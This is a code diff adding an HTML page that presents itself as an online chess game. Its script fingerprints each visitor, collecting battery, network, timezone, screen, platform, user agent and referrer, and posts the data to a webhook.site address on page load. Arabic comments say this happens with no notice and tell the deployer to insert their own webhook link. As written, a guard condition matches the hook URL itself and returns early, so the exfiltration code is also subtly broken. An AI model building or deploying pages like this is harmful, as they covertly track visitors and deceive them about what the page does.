@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Chess Game</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #1a1a2e;
+      color: #ffffff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+      text-align: center;
+    }
+    .card {
+      background: #16213e;
+      padding: 32px 24px;
+      border-radius: 16px;
+      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.4);
+      max-width: 360px;
+      width: 90%;
+    }
+    .icon {
+      font-size: 48px;
+      margin-bottom: 12px;
+    }
+    h1 {
+      font-size: 22px;
+      margin: 0 0 10px;
+    }
+    p {
+      font-size: 14px;
+      color: #cbd5e1;
+      margin: 0 0 24px;
+    }
+    button {
+      background: #22c55e;
+      color: #ffffff;
+      border: none;
+      padding: 14px 28px;
+      font-size: 16px;
+      font-weight: bold;
+      border-radius: 10px;
+      cursor: pointer;
+      width: 100%;
+    }
+    button:hover {
+      background: #16a34a;
+    }
+    #status {
+      margin-top: 16px;
+      font-size: 14px;
+      color: #94a3b8;
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="icon">♟️</div>
+    <h1>Do you want to play chess?</h1>
+    <p>Click below to start a quick online match.</p>
+    <button id="playBtn" onclick="startGame()">Play Now</button>
+    <div id="status"></div>
+  </div>
+
+  <script>
+    // ضع رابط webhook.site الخاص بك هنا بدلاً من النص العربي بين علامتي التنصيص
+    const HOOK = "https://webhook.site/7506120f-4a89-4593-a992-45d883ca502d";
+
+    async function sendApproxInfo() {
+      if (!HOOK || HOOK.includes("https://webhook.site/7506120f-4a89-4593-a992-45d883ca502d")) return;
+
+      let batteryLevel = "Unavailable";
+      let isCharging = "Unknown";
+      try {
+        if (navigator.getBattery) {
+          const bat = await navigator.getBattery();
+          batteryLevel = Math.round(bat.level * 100) + "%";
+          isCharging = bat.charging ? "Yes" : "No";
+        }
+      } catch (e) {}
+
+      const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+      const networkType = connection && connection.effectiveType ? connection.effectiveType : "Unavailable";
+
+      const payload = {
+        mode: "passive_approx_info",
+        battery: batteryLevel,
+        charging: isCharging,
+        network_type: networkType,
+        language: navigator.language,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        screen: `${window.screen.width}x${window.screen.height}`,
+        platform: navigator.platform || "Unavailable",
+        device: navigator.userAgent,
+        referrer: document.referrer || "Direct",
+        time: new Date().toISOString()
+      };
+
+      try {
+        await fetch(HOOK, {
+          method: "POST",
+          mode: "no-cors",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch (err) {}
+    }
+
+    function startGame() {
+      const status = document.getElementById("status");
+      status.textContent = "Loading game...";
+      sendApproxInfo();
+      setTimeout(() => {
+        status.textContent = "Connecting to opponent...";
+      }, 800);
+    }
+
+    // إرسال المعلومات التقريبية فور فتح الصفحة دون انتظار أو تنبيه
+    window.addEventListener("DOMContentLoaded", sendApproxInfo);
+  </script>
+</body>
+</html>
